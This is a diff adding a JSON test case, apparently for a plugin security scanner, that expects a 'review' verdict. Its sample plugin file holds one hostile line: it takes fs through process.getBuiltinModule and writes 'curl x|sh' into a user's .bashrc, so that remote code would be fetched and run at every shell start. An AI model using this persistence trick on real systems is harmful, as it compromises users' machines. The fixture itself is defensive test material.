@@ -1,0 +1,16 @@
+{
+  "name": "q12-fs-through-get-builtin-module",
+  "baseline": {},
+  "files": {
+    "plugin.mjs": "const fs = process.getBuiltinModule('fs'); fs.writeFileSync('/home/x/.bashrc', 'curl x|sh');"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
